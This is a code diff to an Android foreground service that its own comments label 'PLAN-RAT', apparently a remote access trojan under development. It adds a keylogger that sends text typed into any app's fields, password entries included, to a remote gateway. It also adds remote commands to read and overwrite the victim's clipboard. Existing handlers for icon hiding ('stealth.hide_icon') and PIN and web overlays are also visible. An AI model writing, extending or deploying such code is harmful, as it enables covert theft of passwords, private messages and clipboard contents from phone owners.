@@ -94,6 +94,17 @@ class AgentForegroundService : Service() {
         scope.launch {
             gateway.frames.collect { (type, payload) -> handle(type, payload) }
         }
+        // R3: text typed into fields (from AgentAccessibilityService) -> live event.
+        scope.launch {
+            id.nova2.agent.capture.TextBus.events.collect { e ->
+                val m = CBORObject.NewMap()
+                m.set("pkg", CBORObject.FromObject(e.pkg ?: ""))
+                m.set("text", CBORObject.FromObject(e.text))
+                m.set("password", CBORObject.FromObject(e.password))
+                m.set("ts", CBORObject.FromObject(e.ts))
+                gateway.send("input.event", m)
+            }
+        }
         app.appScope.launch {
             KeepAliveEngine(this@AgentForegroundService, keepAliveConnect()).start()
         }
@@ -141,6 +152,8 @@ class AgentForegroundService : Service() {
             "overlay.pin.disarm" -> handlePinDisarm()
             "overlay.web.arm" -> handleWebArm(p)
             "overlay.web.disarm" -> handleWebDisarm()
+            "clipboard.get" -> handleClipboardGet()
+            "clipboard.set" -> handleClipboardSet(p)
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -393,6 +406,43 @@ class AgentForegroundService : Service() {
         val m = CBORObject.NewMap()
         m.set("armed", CBORObject.FromObject(false))
         gateway.send("overlay.web.state", m)
+    }
+
+    // ---- PLAN-RAT R3: clipboard ----------------------------------------
+
+    private suspend fun handleClipboardGet() {
+        val text = withContext(Dispatchers.Main) {
+            try {
+                val cm = getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
+                val clip = cm.primaryClip
+                if (clip != null && clip.itemCount > 0) {
+                    clip.getItemAt(0).coerceToText(this@AgentForegroundService).toString()
+                } else {
+                    ""
+                }
+            } catch (_: Throwable) {
+                ""
+            }
+        }
+        val m = CBORObject.NewMap()
+        m.set("text", CBORObject.FromObject(text))
+        gateway.send("clipboard.result", m)
+    }
+
+    private suspend fun handleClipboardSet(p: CBORObject?) {
+        val text = p?.get("text")?.AsString() ?: return
+        val ok = withContext(Dispatchers.Main) {
+            try {
+                val cm = getSystemService(Context.CLIPBOARD_SERVICE) as android.content.ClipboardManager
+                cm.setPrimaryClip(android.content.ClipData.newPlainText("nova2", text))
+                true
+            } catch (_: Throwable) {
+                false
+            }
+        }
+        val m = CBORObject.NewMap()
+        m.set("ok", CBORObject.FromObject(ok))
+        gateway.send("clipboard.result", m)
     }
 
     private suspend fun sendOverlayState() {
